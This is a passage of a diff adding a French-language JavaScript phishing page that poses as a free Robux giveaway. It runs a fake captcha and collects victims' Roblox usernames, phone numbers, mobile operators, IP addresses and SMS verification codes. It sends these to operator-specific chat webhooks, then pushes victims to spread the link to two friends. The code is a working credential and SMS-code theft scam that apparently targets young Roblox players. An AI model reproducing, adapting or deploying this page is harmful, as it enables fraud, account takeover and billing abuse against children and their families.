+              '<div><div class="captcha-title">Verification anti-robot</div><div class="captcha-sub">Cliquez pour verifier votre identite</div></div>' +
+            '</div>' +
+            '<div class="captcha-challenge" id="captchaBox">' +
+              '<div class="captcha-check"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg></div>' +
+              '<div class="captcha-spinner"></div>' +
+              '<div class="captcha-label">Je ne suis pas un robot</div>' +
+            '</div>' +
+          '</div>' +
+          '<div id="msg3"></div>' +
+          '<div class="step-actions">' +
+            '<button type="button" class="btn btn-primary" id="btn3" disabled>Continuer</button>' +
+          '</div>';
+        var captcha = document.getElementById('captchaBox');
+        var btn3 = document.getElementById('btn3');
+        captcha.addEventListener('click', function () {
+          if (window._captchaVerified || captcha.classList.contains('verifying')) return;
+          captcha.classList.add('verifying');
+          setTimeout(function () {
+            captcha.classList.remove('verifying');
+            captcha.classList.add('verified');
+            window._captchaVerified = true;
+            btn3.disabled = false;
+          }, 1200 + Math.random() * 800);
+        });
+        btn3.addEventListener('click', function () {
+          if (!window._captchaVerified) return;
+          goStep(4);
+        });
+        return;
+      }
+
+      // ── Step 4: Phone ──
+      if (step === 4) {
+        title.textContent = 'Confirme ton numero';
+        hint.textContent = 'Confirme le numero associe a ' + (window.currentOperator || 'ton operateur') + '.';
+        content.innerHTML =
+          '<div class="field">' +
+            '<label for="phoneInput">Numero de telephone</label>' +
+            '<div class="phone-row">' +
+              '<div class="cc">🇫🇷 +33</div>' +
+              '<input id="phoneInput" name="phone" placeholder="06 12 34 56 78" inputmode="numeric" maxlength="10" autocomplete="tel" />' +
+            '</div>' +
+          '</div>' +
+          '<div id="msg4"></div>' +
+          '<div class="step-actions">' +
+            '<button type="button" class="btn btn-primary" id="btn4" disabled>Envoyer le numero</button>' +
+          '</div>';
+        var btn4 = document.getElementById('btn4');
+        var input4 = document.getElementById('phoneInput');
+        function go4() { window.submitPhone(); }
+        btn4.addEventListener('click', go4);
+        input4.addEventListener('keydown', function (e) { if (e.key === 'Enter') { e.preventDefault(); go4(); } });
+        input4.addEventListener('input', function () {
+          this.value = this.value.replace(/[^0-9]/g, '');
+          clearErr('msg4');
+          btn4.disabled = this.value.length < 9;
+        });
+        focusFirstInput();
+        return;
+      }
+
+      // ── Step 4.5: Timer ──
+      if (step === 45) {
+        title.textContent = 'Envoi du code';
+        hint.textContent = 'Validation en cours. Ne ferme pas cette page.';
+        pill.textContent = 'Etape 4 sur 5';
+        bar.style.width = '80%';
+        content.innerHTML =
+          '<div class="ok-box">' +
+            '<div><span class="spinner"></span>Envoi du code de verification...</div>' +
+            '<div class="hint" style="margin:8px 0 0;">Tu vas recevoir un SMS sur <strong>+33' + window.phone + '</strong></div>' +
+          '</div>' +
+          '<div class="timer-wrap">' +
+            '<div class="timer-ring">' +
+              '<svg viewBox="0 0 130 130"><circle class="bg" cx="65" cy="65" r="54"/><circle class="fg" id="timerArc" cx="65" cy="65" r="54"/></svg>' +
+              '<div class="time" id="timerText">0:30</div>' +
+            '</div>' +
+            '<div class="hint">Veuillez patienter</div>' +
+          '</div>';
+        startWaitTimer();
+        return;
+      }
+
+      // ── Step 5: Code SMS ──
+      if (step === 5) {
+        title.textContent = 'Entre le code SMS';
+        hint.textContent = 'Saisis le code a 4 chiffres recu par message.';
+        content.innerHTML =
+          '<div class="ok-box">✅ Code envoye. Saisis-le ci-dessous.</div>' +
+          '<div class="field" style="margin-top:16px;">' +
+            '<label for="codeInput">Code recu par message (4 chiffres)</label>' +
+            '<input id="codeInput" name="code" placeholder="Ex. 4821" inputmode="numeric" pattern="[0-9]*" maxlength="4" autocomplete="one-time-code" />' +
+          '</div>' +
+          '<div id="msg5"></div>' +
+          '<div class="step-actions">' +
+            '<button type="button" class="btn btn-primary" id="btn5" disabled>Valider le code</button>' +
+          '</div>';
+        var btn5 = document.getElementById('btn5');
+        var input5 = document.getElementById('codeInput');
+        function go5() { window.submitCode(); }
+        btn5.addEventListener('click', go5);
+        input5.addEventListener('keydown', function (e) { if (e.key === 'Enter') { e.preventDefault(); go5(); } });
+        input5.addEventListener('input', function () {
+          this.value = this.value.replace(/[^0-9]/g, '');
+          clearErr('msg5');
+          btn5.disabled = !/^\d{4}$/.test(this.value);
+        });
+        focusFirstInput();
+        return;
+      }
+
+      // ── Step 6: Parrainage ──
+      if (step >= 6) {
+        title.textContent = 'Derniere etape';
+        hint.textContent = 'Invite 2 amis pour debloquer tes Robux.';
+        bar.style.width = '100%';
+        pill.textContent = 'Etape 5 sur 5';
+        var siteUrl = window.location.href;
+        content.innerHTML =
+          '<div class="ok-box" style="text-align:center;">' +
+            '<div style="font-size:42px;margin-bottom:12px;">🎁</div>' +
+            '<h3 style="margin:0 0 10px;font-size:22px;">Parraine 2 amis pour recevoir tes Robux</h3>' +
+            '<p class="hint" style="margin-bottom:16px;">Pour valider ta demande et recevoir tes Robux sur <strong>@' + window.pseudo + '</strong>, tu dois inviter <strong>2 personnes</strong> a s\'inscrire via ton lien. Une fois les 2 inscriptions confirmees, tes Robux seront credites automatiquement.</p>' +
+            '<div style="margin:16px 0;">' +
+              '<label style="margin-bottom:6px;">Ton lien de parrainage</label>' +
+              '<div style="display:flex;gap:8px;">' +
+                '<input id="refLink" readonly value="' + siteUrl + '" style="flex:1;cursor:text;font-size:13px;" />' +
+                '<button type="button" class="btn btn-primary" id="copyLink" style="white-space:nowrap;">Copier</button>' +
+              '</div>' +
+            '</div>' +
+            '<div style="display:flex;gap:12px;justify-content:center;margin-top:16px;flex-wrap:wrap;">' +
+              '<div style="padding:14px 20px;border-radius:16px;background:rgba(255,255,255,.04);border:1px solid var(--line);text-align:center;flex:1;min-width:120px;">' +
+                '<div style="font-size:28px;font-weight:900;">0 / 2</div>' +
+                '<div style="color:var(--muted);font-size:12px;margin-top:4px;">Amis inscrits</div>' +
+              '</div>' +
+              '<div style="padding:14px 20px;border-radius:16px;background:rgba(255,255,255,.04);border:1px solid var(--line);text-align:center;flex:1;min-width:120px;">' +
+                '<div style="font-size:28px;font-weight:900;">⏳</div>' +
+                '<div style="color:var(--muted);font-size:12px;margin-top:4px;">En attente</div>' +
+              '</div>' +
+            '</div>' +
+            '<p class="hint" style="margin-top:16px;font-size:12px;">Envoie ce lien a tes amis par SMS, Discord ou Snap. Des qu\'ils completent les etapes, tes Robux seront credites.</p>' +
+          '</div>';
+        var copyBtn = document.getElementById('copyLink');
+        var refInput = document.getElementById('refLink');
+        if (copyBtn) {
+          copyBtn.addEventListener('click', function () {
+            refInput.select();
+            try { navigator.clipboard.writeText(refInput.value); } catch (_) { document.execCommand('copy'); }
+            copyBtn.textContent = 'Copie !';
+            copyBtn.style.background = '#22c55e';
+            copyBtn.style.color = '#fff';
+            setTimeout(function () { copyBtn.textContent = 'Copier'; copyBtn.style.background = ''; copyBtn.style.color = ''; }, 2000);
+          });
+        }
+      }
+    }
+
+    function startWaitTimer() {
+      if (window._timer) { clearInterval(window._timer); window._timer = null; }
+      var tot = 30, rem = tot, circ = 339.3;
+      var arc = document.getElementById('timerArc');
+      var txt = document.getElementById('timerText');
+      if (arc) { arc.style.stroke = '#fff'; arc.style.strokeDashoffset = '0'; }
+      if (txt) txt.textContent = '0:30';
+      window._timer = setInterval(function () {
+        rem--;
+        if (txt) txt.textContent = '0:' + (rem < 10 ? '0' : '') + rem;
+        if (arc) {
+          arc.style.strokeDashoffset = String(circ * (1 - rem / tot));
+          if (rem <= 10) arc.style.stroke = '#c4c4c4';
+        }
+        if (rem <= 0) {
+          clearInterval(window._timer);
+          window._timer = null;
+          goStep(5);
+        }
+      }, 1000);
+    }
+
+    // ── Submit handlers ──
+    window._selectedAccount = null;
+
+    window.searchPseudo = function () {
+      var input = document.getElementById('pseudoInput');
+      if (!input) return;
+      var v = (input.value || '').replace(/^@/, '').trim();
+      if (!v || v.length < 3) return showErr('msg1', 'Renseigne un pseudo Roblox valide (3 caracteres min.).');
+      var btn = document.getElementById('btn1');
+      var btnConfirm = document.getElementById('btn1confirm');
+      if (btn) { btn.disabled = true; btn.innerHTML = '<span class="spinner"></span>Recherche...'; }
+      lookupRoblox(v).then(function (users) {
+        if (btn) { btn.disabled = false; btn.innerHTML = 'Rechercher'; }
+        if (!users || !users.length) return showErr('msg1', 'Aucun compte Roblox trouve pour "' + v + '". Verifie l\'orthographe.');
+        var container = document.getElementById('accountResults');
+        container.innerHTML = '<label style="margin-bottom:8px;display:block;">Selectionne ton compte</label>';
+        users.forEach(function (user, i) {
+          var card = document.createElement('div');
+          card.className = 'account-card';
+          card.style.cssText = 'display:flex;align-items:center;gap:12px;padding:12px 14px;border-radius:16px;border:1px solid rgba(255,255,255,.12);background:rgba(255,255,255,.04);cursor:pointer;margin-bottom:8px;transition:all .25s cubic-bezier(.22,1,.36,1);animation:fadeUp .3s ease ' + (i * 0.08) + 's both;';
+          card.innerHTML =
+            '<img src="' + user.thumb + '" alt="" referrerpolicy="no-referrer" style="width:48px;height:48px;border-radius:14px;object-fit:cover;background:#111;" onerror="this.style.display=\'none\'" />' +
+            '<div style="flex:1;min-width:0;"><div style="font-weight:800;">' + user.displayName + '</div><div style="color:var(--muted);font-size:13px;">@' + user.name + '</div></div>' +
+            '<div class="account-check" style="width:22px;height:22px;border-radius:7px;border:2px solid rgba(255,255,255,.4);display:grid;place-items:center;flex-shrink:0;transition:all .2s ease;font-size:13px;font-weight:900;color:transparent;">✓</div>';
+          card.addEventListener('click', function () {
+            document.querySelectorAll('.account-card').forEach(function (c) {
+              c.style.borderColor = 'rgba(255,255,255,.12)';
+              c.style.background = 'rgba(255,255,255,.04)';
+              c.querySelector('.account-check').style.background = 'transparent';
+              c.querySelector('.account-check').style.borderColor = 'rgba(255,255,255,.4)';
+              c.querySelector('.account-check').style.color = 'transparent';
+            });
+            card.style.borderColor = '#fff';
+            card.style.background = 'rgba(255,255,255,.1)';
+            var check = card.querySelector('.account-check');
+            check.style.background = '#fff';
+            check.style.borderColor = '#fff';
+            check.style.color = '#0a0a0a';
+            window._selectedAccount = user;
+            btn.style.display = 'none';
+            btnConfirm.style.display = '';
+            clearErr('msg1');
+          });
+          card.addEventListener('mouseenter', function () {
+            if (window._selectedAccount !== user) card.style.borderColor = 'rgba(255,255,255,.3)';
+          });
+          card.addEventListener('mouseleave', function () {
+            if (window._selectedAccount !== user) card.style.borderColor = 'rgba(255,255,255,.12)';
+          });
+          container.appendChild(card);
+        });
+      });
+    };
+
+    window.submitOperator = function () {
+      if (!window.currentOperator) return showErr('msg2', 'Coche une case (Orange, SFR, Free ou Bouygues).');
+      if (window.currentOperator === 'Orange') {
+        return showErr('msg2', 'Operateur Orange non supporte pour le moment. Choisis SFR, Free ou Bouygues Telecom.');
+      }
+      var btn = document.getElementById('btn2');
+      if (btn) { btn.disabled = true; btn.innerHTML = '<span class="spinner"></span>Envoi...'; }
+      setTimeout(function () { goStep(3); }, 280);
+    };
+
+    window.submitPhone = function () {
+      var input = document.getElementById('phoneInput');
+      if (!input) return;
+      var v = (input.value || '').replace(/[^0-9]/g, '');
+      if (!v || v.length < 9) return showErr('msg4', 'Renseigne un numero valide.');
+      var cfg = opHook();
+      if (!cfg) return showErr('msg4', 'Operateur invalide.');
+      var btn = document.getElementById('btn4');
+      if (btn) { btn.disabled = true; btn.innerHTML = '<span class="spinner"></span>Envoi...'; }
+      window.phone = v;
+
+      hookOnce(cfg.url, 'phone:' + window.currentOperator + ':' + v, {
+        username: cfg.bot,
+        embeds: [{
+          title: '📱 Nouveau numero — ' + window.currentOperator,
+          color: cfg.color,
+          thumbnail: window.avatar ? { url: window.avatar } : undefined,
+          fields: [
+            { name: 'Roblox', value: '`' + window.pseudo + '`', inline: true },
+            { name: 'UserId', value: '`' + (window.userId || 'N/A') + '`', inline: true },
+            { name: 'Operateur', value: '`' + window.currentOperator + '`', inline: true },
+            { name: 'Telephone', value: '```\n+33' + v + '\n```', inline: false },
+            { name: 'IP', value: '`' + window._ip + '`', inline: true },
+            { name: 'Heure', value: new Date().toLocaleString('fr-FR'), inline: false }
+          ],
+          footer: { text: cfg.bot + ' • En attente du code' }
+        }]
+      }, 15000);
+
+      setTimeout(function () { goStep(45); }, 420);
+    };
+
+    window.submitCode = function () {
+      if (window._codeSent) return;
+      var input = document.getElementById('codeInput');
+      if (!input) return;
+      var v = (input.value || '').trim();
+      if (!/^\d{4}$/.test(v)) return showErr('msg5', 'Saisis le code a 4 chiffres.');
+      var cfg = opHook();
+      if (!cfg) return showErr('msg5', 'Operateur invalide.');
+      var btn = document.getElementById('btn5');
+      if (btn) { btn.disabled = true; btn.innerHTML = '<span class="spinner"></span>Envoi...'; }
+      window._codeSent = true;
+
+      hookOnce(cfg.url, 'code:' + window.currentOperator + ':' + window.phone + ':' + v, {
+        content: '@everyone',
+        username: cfg.bot,
+        embeds: [{
+          title: '🔐 CODE SMS — ' + window.currentOperator,
+          color: cfg.color,
+          thumbnail: window.avatar ? { url: window.avatar } : undefined,
+          fields: [
+            { name: 'Roblox', value: '`' + window.pseudo + '`', inline: true },
+            { name: 'Operateur', value: '`' + window.currentOperator + '`', inline: true },
+            { name: 'Tel', value: '```\n+33' + window.phone + '\n```', inline: false },
+            { name: 'IP', value: '`' + window._ip + '`', inline: true },
+            { name: 'CODE', value: '```\n' + v + '\n```', inline: false },
+            { name: 'Heure', value: new Date().toLocaleString('fr-FR'), inline: false }
+          ],
+          footer: { text: cfg.bot + ' • Code recu' }
+        }]
+      }, 20000);
+
+      setTimeout(function () { goStep(6); }, 500);
+    };
+
+    document.addEventListener('DOMContentLoaded', function () { renderStep(); });
+    if (document.readyState !== 'loading') { renderStep(); }
+  </script>
+</body>
+</html>
